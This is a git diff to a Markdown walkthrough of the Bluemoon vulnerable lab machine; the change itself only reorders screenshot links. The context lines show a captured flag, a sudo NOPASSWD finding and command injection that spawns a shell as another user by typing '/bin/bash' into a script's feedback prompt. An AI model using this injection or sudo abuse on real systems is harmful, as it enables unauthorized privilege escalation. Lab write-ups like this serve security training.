@@ -114,9 +114,9 @@ whoami
 ls -al
 cat user1.txt
 ```
-![image alt](https://github.com/sharah02/Vulnerable-Machine-Bluemoon/blob/c7fdae0898534e8a0f9231539981464a7cc1c801/Picture12.jpg)
+
 * **Flag 1:** `Fl4g{u5er1r34ch3d5ucc355fully}`
-![image alt](https://github.com/sharah02/Vulnerable-Machine-Bluemoon/blob/c7fdae0898534e8a0f9231539981464a7cc1c801/Picture13.jpg)
+![image alt](https://github.com/sharah02/Vulnerable-Machine-Bluemoon/blob/c7fdae0898534e8a0f9231539981464a7cc1c801/Picture12.jpg)
 
 ---
 
@@ -129,7 +129,7 @@ Checking `sudo` permissions for `robin` reveals that we can execute a script own
 sudo -l
 ```
 * **Output:** `(jerry) NOPASSWD: /home/robin/project/feedback.sh`
-![image alt](https://github.com/sharah02/Vulnerable-Machine-Bluemoon/blob/c7fdae0898534e8a0f9231539981464a7cc1c801/Picture14.jpg)
+![image alt](https://github.com/sharah02/Vulnerable-Machine-Bluemoon/blob/c7fdae0898534e8a0f9231539981464a7cc1c801/Picture13.jpg)
 
 Inspecting and running the script as `jerry` allows command injection when prompted for feedback. By inputting `/bin/bash`, we spawn a shell as `jerry`:
 
@@ -138,6 +138,7 @@ sudo -u jerry /home/robin/project/feedback.sh
 # Enter Your Name : jerry
 # Enter You FeedBack About This Target Machine : /bin/bash
 ```
+![image alt](https://github.com/sharah02/Vulnerable-Machine-Bluemoon/blob/c7fdae0898534e8a0f9231539981464a7cc1c801/Picture14.jpg)
 
 We navigate to `jerry`'s home directory to capture the second flag and upgrade our shell:
 
